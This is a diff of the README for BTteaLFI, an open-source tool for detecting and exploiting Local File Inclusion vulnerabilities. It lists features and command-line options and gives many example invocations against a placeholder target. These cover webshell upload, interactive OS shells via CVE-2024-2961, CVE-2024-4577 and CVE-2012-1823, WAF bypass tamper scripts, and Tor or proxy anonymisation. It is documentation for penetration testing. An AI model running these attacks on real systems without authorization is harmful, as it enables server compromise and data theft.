@@ -1,29 +1,110 @@
-This project is licensed under the GNU General Public License v2.0 (GPLv2).
-See the 'LICENSE.txt' file for details.
 
-Current version: `v3.0#beta.19`, For the changelog, please see `ChangeLog.md`.
+This project is licensed under the [GNU General Public License v2.0 (GPLv2)](LICENSE.txt).
+
+Current version: `v3.0#beta.19`. For the changelog, please see ChangeLog.md.
+
+## Disclaimer
+
+This tool is intended for authorized security testing and research purposes only. Unauthorized use of this tool against targets is illegal. Users are solely responsible for compliance with all applicable laws.
+
 
 <div align="center">
 
-# bttealfi
-![](data/img/logo.png)
+# BTteaLFI
+
+![BTteaLFI](data/img/logo.png)
+
+**Automated LFI vulnerability detection and exploitation tool — built for penetration testers**
+
+[![Python 3.x](https://img.shields.io/badge/python-3.x-blue.svg)](https://www.python.org/)
+[![License: GPLv2](https://img.shields.io/badge/license-GPLv2-red.svg)](LICENSE.txt)
+[![Version](https://img.shields.io/badge/version-v3.0%23beta.19-green.svg)](ChangeLog.md)
+
+**English** | [繁體中文](README-zh-TW.md)
 
 </div>
 
-bttealfi is an open-source penetration testing tool that can automatically detect and exploit LFI vulnerabilities. It offers a wide range of parameters and uses content-based detection techniques to try to uncover potential weaknesses.
+---
 
-If a penetration tester is highly familiar with LFI vulnerabilities, they can leverage CVE-2024-4577 to enumerate files (in cases where RCE is blocked by a WAF), or if they have SQL injection-to-LFI access, this tool can save time on enumerating or downloading files, thereby further exposing target information and weaknesses.
 
-# Screenshots
-![](data/img/bttealfi_screenshot.png)
+BTteaLFI is an open-source penetration testing tool that automatically detects and exploits Local File Inclusion (LFI) vulnerabilities. With a sqlmap-like interface, it supports 12 detection techniques, covering everything from basic file reading to Remote Code Execution (RCE).
 
-# Installation
+Pure Python implementation, **zero external dependencies** — just clone and run.
 
-`git clone https://github.com/BTtea/BTteaLFI.git`
 
-Only supports Python 3.x versions
 
-# Usage
+## Screenshot
+![Full scan](data/img/readfile.png)
+
+
+## Features
+
+| Category | Description |
+|----------|-------------|
+| **12 Detection Techniques** | Absolute Path (AP), Relative Path (RP), php://filter (PHP_F), Suffix Truncation (ST), Wrapper (WRAP), RFI, SSRF, Race Condition (RC), Session Upload Progress (SUP), pearcmd.php (PEAR), PHP CGI (CGI), Gopherus (GOP) |
+| **Interactive OS Shell** | 7 RCE methods, including CVE-2024-2961 glibc iconv heap exploitation (automatic libc download, memory layout scanning, three-tier attack strategy) |
+| **CVE-2024-4577** | PHP CGI argument injection (`%AD` soft hyphen bypass), supports file reading and RCE on Windows |
+| **Interactive LFI Shell** | Quickly browse the target file system, with php://filter base64 auto-decoding and `--dump` for local download |
+| **Proxy & Anonymity** | HTTP/SOCKS4/SOCKS5 proxy, proxy rotation, Tor anonymity network, Burp Suite compatible |
+| **Burp Suite Integration** | Load raw HTTP request files (`-r`), proxy mode auto-increases timeout |
+| **Tamper Scripts** | Custom WAF bypass rules with multi-script chaining |
+| **Session Management** | Automatically saves scan results to avoid redundant testing |
+| **Zero Dependencies** | Pure Python stdlib implementation, no `pip install` required |
+
+## Installation
+
+Requires only Python 3.x. No additional packages needed.
+
+```bash
+git clone https://github.com/BTtea/BTteaLFI.git
+cd BTteaLFI
+python bttealfi.py -h
+```
+
+## Demo
+
+### Full Scan — Automatically detect available techniques
+![Full scan](data/img/readfile.png)
+
+### Interactive LFI Shell
+![lfi-shell](data/img/lfi-shell.png)
+
+### CVE-2024-2961 — glibc iconv heap overflow to OS Shell
+![CVE-2024-2961 os-shell](data/img/readfile_2_os-shell(cve-2024-2961).png)
+
+### CVE-2024-4577 — PHP CGI argument injection to OS Shell (Windows)
+![CVE-2024-4577 os-shell](data/img/CVE-2024-4577.png)
+
+
+## Quick Start
+
+```bash
+# Basic scan
+python bttealfi.py -u "http://target/vuln.php?page=" --batch
+
+# POST parameter
+python bttealfi.py -u "http://target/vuln.php" --data "page=" --batch
+
+# JSON parameter
+python bttealfi.py -u "http://target/vuln.php" --data '{"page":""}' --batch
+
+# Basic scan (mark injection point with *)
+python bttealfi.py -u "http://target/vuln.php?page=*" --batch
+
+# Load Burp Suite raw request file
+python bttealfi.py -r request.txt --batch
+
+# Get interactive OS Shell (auto-selects best RCE method)
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --batch
+
+# Interactive LFI Shell (quickly read target files)
+python bttealfi.py -u "http://target/vuln.php?page=" --lfi-shell --batch
+```
+
+## Usage
+
+<details>
+<summary>Full parameter list</summary>
 
 ```
 $ python bttealfi.py -h
@@ -32,13 +113,17 @@ $ python bttealfi.py -h
     /  ┣┫ ┃ ╋┏┓┏┓┃ ┣ ┃
  . /   ┻┛ ┻ ┗┗ ┗┻┗┛┻ ┻  https://github.com/BTtea/BTteaLFI
 
-optional arguments:
+options:
   -h, --help            show this help message and exit
+  --technique TECHNIQUE
+                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, GOP, RC, SUP, PEAR, CGI
+  --skip-technique SKIP_TECHNIQUE
+                        Skip specified testing techniques (e.g. --skip-technique AP,ST)
   -p PARAM              Specify parameters
   --skip PARAM          skip parameters
 
 Target:
-  -u URL, --url URL     input URL
+  -u, --url URL         input URL
   -r REQUESTFILE        Load HTTP request from a file (e.g. saved from Burp Suite)
   --data DATA           POST data
   --force-ssl           Force usage of SSL/HTTPS for requests (useful with -r)
@@ -50,57 +135,44 @@ General:
 Request:
   --method METHOD       Method
   --cookie COOKIE       cookie session
-  -H HEADER, --header HEADER
-                        headers
+  -H, --header HEADER   headers
   --random-agent        Use randomly selected HTTP User-Agent header value
   --tamper TAMPER       tamper file
   --timeout Number      Time to wait for the web page response, default is 5 seconds (30 when using proxy)
   --retries Number      Number of retries on connection failure, default is 5
-  --proxy PROXY         Use a proxy (e.g. --proxy "http://127.0.0.1:8080"
-                        or --proxy "socks5://127.0.0.1:9050")
-  --proxy-cred CRED     Proxy authentication credentials (username:password)
-  --proxy-file FILE     Load proxy list from file for round-robin rotation
+  --proxy PROXY         Use a proxy (e.g. --proxy "http://127.0.0.1:8080" or --proxy "socks5://127.0.0.1:9050")
+  --proxy-cred PROXY_CRED
+                        Proxy authentication credentials (username:password)
+  --proxy-file PROXY_FILE
+                        Load proxy list from file for round-robin rotation
   --tor                 Use Tor anonymity network (default: SOCKS5 127.0.0.1:9050)
-  --tor-port PORT       Set Tor proxy port (default: 9050)
-  --tor-type TYPE       Set Tor proxy type: SOCKS4, SOCKS5, HTTP (default: SOCKS5)
+  --tor-port TOR_PORT   Set Tor proxy port (default: 9050)
+  --tor-type {SOCKS4,SOCKS5,HTTP}
+                        Set Tor proxy type (default: SOCKS5)
   --check-tor           Check that Tor is used properly
 
 Testing:
   --prefix PREFIX       Specify prefix
   --suffix SUFFIX       Specify suffix
-  --technique TECHNIQUE
-                        Specify testing techniques: AP, RP, PHP_F, ST, WRAP, RFI, SSRF, GOP, RC, SUP, PEAR, CGI
-  --skip-technique TECHNIQUE
-                        Skip specified testing techniques (e.g. --skip-technique AP,ST).
-                        Mutually exclusive with --technique
   --php-wrap PHP_WRAP   Default test keywords for 'php://filter'
   --suffix-ext SUFFIX_EXT
                         Forced file extension appended by include() (e.g. --suffix-ext .php)
-  --rc-count NUMBER     Max race condition attempts for RC/SUP techniques.
-                        Default: 500
-  --tmp-dir DIR         Custom temp directory for RC/SUP webshell placement
-                        (e.g. --tmp-dir /tmp or --tmp-dir C:/xampp/tmp)
+  --rc-count RC_COUNT   Max race condition attempts for RC/SUP techniques. Default: 500
+  --tmp-dir TMP_DIR     Custom temp directory for RC/SUP webshell placement (e.g. --tmp-dir /tmp or --tmp-dir C:/xampp/tmp)
   --level {1,2,3}       File type detection level. Default: 1
   --backend-app {all,php,aspx,jsp}
                         Web backend technology (php, aspx, jsp). Default: all.
   --os-shell            Prompt for an interactive OS command shell via RCE
-  --web-root WEB_ROOT   Web document root path for webshell upload (e.g. /var/www/html).
-                        Auto-detected if omitted
+  --web-root WEB_ROOT   Web document root path for webshell upload (e.g. /var/www/html). Auto-detected if omitted
   --direct-pwn          Skip webshell upload and use direct command execution mode (CVE-2024-2961)
   --lfi-shell           Prompt for an interactive LFI shell
   --move Number         Number of path traversal levels, default is 8
   --path-depth Number   Traversal range for testing LFI path depth, default is 0
-  --st-range MAX-MIN    Suffix truncation test range (e.g. 4096-3900).
-                        Default: 4096-4000 for Linux, 256-100 for Windows
-  --phpinfo URL         URL of a phpinfo() page on the target for race
-                        condition attacks (e.g. http://target/info.php)
-  --phpinfo-req FILE    Load raw HTTP request file for phpinfo (Burp Suite
-                        style). Use when phpinfo requires POST parameters
-                        or custom headers
-  --callback-host HOST  Your IP/hostname reachable from the target for
-                        out-of-band RFI/SSRF detection (e.g. 192.168.1.100)
-  --callback-port PORT  Fixed port for the SSRF callback listener.
-                        Default: random port in 49152-65535
+  --st-range MAX-MIN    Suffix truncation test range (e.g. 4096-3900). Default: 4096-4000 for Linux, 256-100 for Windows
+  --phpinfo URL         URL of a phpinfo() page on the target for race condition attacks (e.g. http://target/info.php)
+  --phpinfo-req FILE    Load raw HTTP request file for phpinfo (Burp Suite style). Use when phpinfo requires POST parameters or custom headers
+  --callback-host HOST  Your IP/hostname reachable from the target for out-of-band SSRF detection (e.g. 192.168.1.100)
+  --callback-port PORT  Fixed port for the SSRF callback listener. Default: random port in 49152-65535
   --callback-timeout SECONDS
                         Seconds to wait for RFI/SSRF callback. Default: 5
   --skip-xss            Skip XSS payload testing
@@ -125,208 +197,116 @@ Miscellaneous:
   --os OS type          Specify the backend operating system
 ```
 
-* Basic parameters: mark the injection point with '*'
+</details>
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch`
+#### Specifying Techniques
 
-  * POST
+```bash
+# Test only specific techniques
+python bttealfi.py -u "http://target/vuln.php?page=" --technique RFI,SSRF --callback-host 192.168.1.100 --batch
 
-    `python bttealfi.py -u "http://target/vuln.php" --data "page=*" --batch`
-  
-  * JSON
+# Skip specific techniques (mutually exclusive with --technique)
+python bttealfi.py -u "http://target/vuln.php?page=" --skip-technique AP,ST --batch
 
-    `python bttealfi.py -u "http://target/vuln.php" --data '{"page":"*"}' --batch`
+# Custom suffix truncation range
+python bttealfi.py -u "http://target/vuln.php?page=" --technique ST --st-range 4096-3900 --batch
 
-* Clear all session records for the target domain
+# PHP CGI argument injection (CVE-2012-1823 / CVE-2024-4577)
+python bttealfi.py -u "http://target/vuln.php?page=" --technique CGI --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --flush-session`
+#### RCE & OS Shell
 
-* Clear only the session record for the current URL path and parameters
+```bash
+# Auto-select best RCE method for OS Shell
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --flush-current-session`
+# Specify webshell upload directory
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --web-root /var/www/html --batch
 
-* Run a scan without loading or saving session data (like sqlmap's `--fresh-queries`)
+# Skip webshell upload, use CVE-2024-2961 direct command execution
+python bttealfi.py -u "http://target/vuln.php?page=" --os-shell --direct-pwn --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch --fresh-queries`
+# Race condition attack (requires phpinfo page)
+python bttealfi.py -u "http://target/vuln.php?page=" --phpinfo http://target/phpinfo.php --technique AP,RP,RC,SUP --batch
+```
 
-* You can add the `-v` parameter to set the verbosity level of messages [0-6]
+#### LFI Shell
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3`
+```bash
+# Interactive LFI Shell
+python bttealfi.py -u "http://target/vuln.php?page=" --lfi-shell --batch
 
-* You can use the `--move` parameter to set the path traversal depth, default is 8
+# With content filtering and local download
+python bttealfi.py -u "http://target/vuln.php?page=" --lfi-shell --detect-prefix "prefix" --detect-suffix "suffix" --dump --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --move 8`
+#### Proxy & Anonymity
 
-  If you already know the path depth and don’t want to traverse, use `--path-depth`. All techniques (RC, SUP, ST, PEAR, os-shell) will apply this depth automatically
+```bash
+# HTTP proxy (Burp Suite compatible)
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy "http://127.0.0.1:8080" --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --path-depth 3`
+# Proxy authentication
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy "http://127.0.0.1:8080" --proxy-cred "user:pass" --batch
 
-* You can use `--test-skip` to skip testing certain payloads based on the messages, for example if the info contains `passwd` or `relative path access`
+# Proxy rotation
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy-file proxies.txt --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --test-skip "passwd,relative path access"`
+# SOCKS5 proxy
+python bttealfi.py -u "http://target/vuln.php?page=" --proxy "socks5://127.0.0.1:9050" --batch
 
-* You can customize the payload by adding a prefix and/or suffix
+# Tor anonymity network
+python bttealfi.py -u "http://target/vuln.php?page=" --tor --check-tor --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --prefix "test/" --suffix "%00"`
+#### Session Management
 
-* If the target has a WAF or filters, you can use the `--tamper` parameter to apply predefined bypass scripts. You can also write your own scripts for the tool to use. To bypass multiple rules, separate scripts with commas (FIFO order is applied)
+```bash
+# Flush all sessions for the domain
+python bttealfi.py -u "http://target/vuln.php?page=" --flush-session --batch
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --tamper dotslashobfuscate,base64encode`
+# Flush session for current URL only
+python bttealfi.py -u "http://target/vuln.php?page=" --flush-current-session --batch
 
-* When you successfully exploit the target and list payloads, use `--lfi-shell` to easily enumerate files on the target system
+# Run without loading or saving session data (like sqlmap's --fresh-queries)
+python bttealfi.py -u "http://target/vuln.php?page=" --fresh-queries --batch
+```
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell`
+## Supported Techniques
 
-  If the target’s response contains too much extra information, affecting the retrieved file content, use `--detect-prefix` and `--detect-suffix` to specify the content range to capture
+| Code | Technique | Description |
+|------|-----------|-------------|
+| AP | Absolute Path | Direct absolute path access |
+| RP | Relative Path | `../` path traversal |
+| PHP_F | php://filter | Read source code via PHP filter wrapper (base64 auto-decode) |
+| ST | Suffix Truncation | Exploit OS path length limits to truncate appended suffix (Linux 4096 / Windows 256) |
+| WRAP | Wrapper Detection | Detect `data://`, `expect://`, `input://` and other PHP wrappers |
+| RFI | Remote File Inclusion | Remote file inclusion (Out-of-Band callback detection) |
+| SSRF | Server-Side Request Forgery | Server-side request forgery detection |
+| RC | Race Condition | phpinfo() race condition exploitation (requires `--phpinfo`) |
+| SUP | Session Upload Progress | PHP Session Upload Progress race condition |
+| PEAR | pearcmd.php | Exploit PEAR installer to write webshell |
+| CGI | PHP CGI Injection | CVE-2012-1823 / CVE-2024-4577 argument injection |
+| GOP | Gopherus | gopher:// protocol exploitation |
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell --detect-prefix "content prefix" --detect-suffix "content suffix"`
+## OS Shell RCE Methods
 
-  If you don’t need to display content, or you just want to download some binary files, use `--dump` to automatically save the retrieved files locally
+When an exploitable vulnerability is detected, `--os-shell` attempts the following RCE methods in order:
 
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --batch -v 3 --lfi-shell --dump`
+1. **data:// wrapper** — Direct PHP code execution
+2. **php://filter + CVE-2024-2961** — glibc iconv heap overflow, no outbound connection needed
+3. **php://input** — POST body injection
+4. **phpinfo() Race Condition** — Race condition to write temp file
+5. **Session Upload Progress** — PHP session race condition
+6. **pearcmd.php** — PEAR installer webshell write
+7. **CVE-2024-4577 / CVE-2012-1823** — PHP CGI argument injection
 
-* Load a raw HTTP request file saved from Burp Suite
+Supports `disable_functions` bypass: when `system()` is disabled, automatically tries `passthru()`, `exec()`, `shell_exec()`, `popen()`, `proc_open()` and other alternative functions.
 
-  `python bttealfi.py -r request.txt --batch`
 
-  * Force HTTPS when the request file doesn't specify it
+## Acknowledgments
 
-    `python bttealfi.py -r request.txt --force-ssl --batch`
-
-* Specify testing techniques
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique RFI,SSRF --callback-host 192.168.1.100 --batch`
-
-* Skip specific testing techniques (mutually exclusive with `--technique`)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --skip-technique AP,ST --batch`
-
-* Adjust RFI/SSRF callback wait time (default: 5 seconds)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique RFI,SSRF --callback-host 192.168.1.100 --callback-timeout 10 --batch`
-
-* Test suffix truncation with a custom range
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique ST --st-range 4096-3900 --batch`
-
-* Test PHP wrappers only
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique WRAP --batch`
-
-* Race condition attacks (requires a phpinfo page)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --batch`
-
-* Session upload progress race condition (works without `--phpinfo`)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique SUP --batch`
-
-  With phpinfo for auto-detecting session settings:
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique SUP --batch`
-
-* When phpinfo requires POST parameters or custom headers (Burp Suite raw request file)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo-req phpinfo.req --technique RC --batch`
-
-* Adjust max race attempts for RC/SUP techniques
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --rc-count 500 --batch`
-
-* Exploit pearcmd.php (requires PHP Docker with register_argc_argv=On)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --batch`
-
-  config-create method requires no outbound connection; install method needs `--callback-host`:
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique PEAR --callback-host 192.168.1.100 --batch`
-
-* Test PHP CGI argument injection (CVE-2012-1823 / CVE-2024-4577)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --technique CGI --batch`
-
-* Interactive OS command shell via RCE
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --batch`
-
-  Specify the web document root path for webshell upload:
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --web-root /var/www/html --batch`
-
-* Skip webshell upload and use direct command execution mode (CVE-2024-2961)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --os-shell --direct-pwn --batch`
-
-* Route traffic through a proxy (HTTP/SOCKS4/SOCKS5, compatible with Burp Suite)
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --proxy "http://127.0.0.1:8080" --batch`
-
-  With proxy authentication:
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --proxy "http://proxy:8080" --proxy-cred "user:pass" --batch`
-
-  Round-robin rotation from a proxy list file:
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --proxy-file proxies.txt --batch`
-
-* Route traffic through the Tor anonymity network
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --tor --check-tor --batch`
-
-  Custom Tor port and proxy type:
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --tor --tor-port 9150 --tor-type SOCKS5 --batch`
-
-* Specify a custom temp directory for RC/SUP webshell placement
-
-  `python bttealfi.py -u "http://target/vuln.php?page=*" --phpinfo http://target/info.php --technique RC --tmp-dir /tmp --batch`
-
-# Some demo screenshots
-#### Using debug parameters
-![](data/img/debug.png)
-
-#### Custom prefixes and suffixes
-![](data/img/prefix_suffix.png)
-
-#### Use the `--lfi-shell` parameter to quickly traverse file contents
-![](data/img/lfi_shell.png)
-
-#### Use `--detect-prefix` to define a prefix to limit captured content, and use `--dump` to save the retrieved content locally (without displaying it). Additionally, use `--answer` to specify the chosen response when a prompt appears.
-![](data/img/lfi_shell_detect_prefix_dump_answer.png)
-
-# Notes
-sqlmap is truly a perfect and outstanding tool, making my penetration testing work convenient and fast. However, there isn’t a fully automated tool for LFI that I find really practical. I also grew tired of having to redesign exploitation scripts every time I discovered an LFI vulnerability. Therefore, I developed this project based on my own experience and by referencing sqlmap’s operational mechanisms. Every time I complete a feature, I increasingly appreciate how truly powerful and outstanding sqlmap is.
-
-~~That said, this project has not fully met my expectations. There are many advanced features I want to implement but haven’t yet, mostly due to my limited programming experience, which makes maintaining the code difficult. In fact, I was preparing for a fourth refactoring of this project 😉~~
-
-Since 2026/12/08, Claude Opus 4.6 has been assisting with maintenance, and the project’s maintenance and development have made tremendous progress.
-
-
-# Future Development Goals
-* ~~Refactor the code and optimize modularizable functions as well as verbose implementations~~ ✅ v3.0#beta.01
-* ~~Introduce 4096 (Linux) and 256 (Windows) suffix truncation testing techniques~~ ✅ v3.0#beta.03
-* ~~Added RFI and SSRF testing techniques~~ ✅ v3.0#beta.03
-* ~~Added detection techniques for various wrappers~~ ✅ v3.0#beta.03
-* ~~Add a new parameter `-r`~~ ✅ v3.0#beta.03
-* ~~Add a new parameter `--phpinfo`~~ ✅ v3.0#beta.04
-* ~~Add a key parameter `--os-shell`~~ ✅ v3.0#beta.05
-* ~~Extensions of the `--os-shell` feature~~ ✅ v3.0#beta.06:
-  * ~~Exploit RCE for all detected techniques~~ ✅ v3.0#beta.05
-  * ~~Detect and exploit pearcmd.php~~ ✅ v3.0#beta.05
-  * ~~Detect and exploit CVE-2012-1823~~ ✅ v3.0#beta.05
-  * ~~Detect and exploit CVE-2024-4577~~ ✅ v3.0#beta.05
-  * ~~Detect and exploit CVE-2024-2961~~ ✅ v3.0#beta.06 (full heap exploitation with three-tier strategy)
-  * ~~Exploit phpinfo.php through race conditions~~ ✅ v3.0#beta.04
-  * ~~Exploit Session Upload Progress via race conditions~~ ✅ v3.0#beta.04
-* ~~Split `os_shell.py` into modular `lib/os_shell/` package~~ ✅ v3.0#beta.17
-* ~~Create connection abstraction (`lib/connection.py`) for future proxy/Tor support~~ ✅ v3.0#beta.17
-* ~~Multi-function RCE fallback (`disable_functions` bypass)~~ ✅ v3.0#beta.16
-* ~~Add proxy support (`--proxy`, `--proxy-cred`, `--proxy-file`)~~ ✅ v3.0#beta.18
-* ~~Add Tor support (`--tor`, `--tor-port`, `--tor-type`, `--check-tor`)~~ ✅ v3.0#beta.18
-
-
-# Acknowledgements
-* Thanks to `onefiresticks` for guidance on code architecture design.
-* Thanks to `fzwww` for helping optimize parts of the source code.
-
-* Thanks to `r888800009` for guidance and suggestions on modularization during the fourth refactor.
+- [onefiresticks](https://github.com/onefiresticks) — Code architecture design guidance
+- [fzwww](https://github.com/fzwww) — Source code optimization
+- [r888800009](https://github.com/r888800009) — Fourth refactoring modularization advice
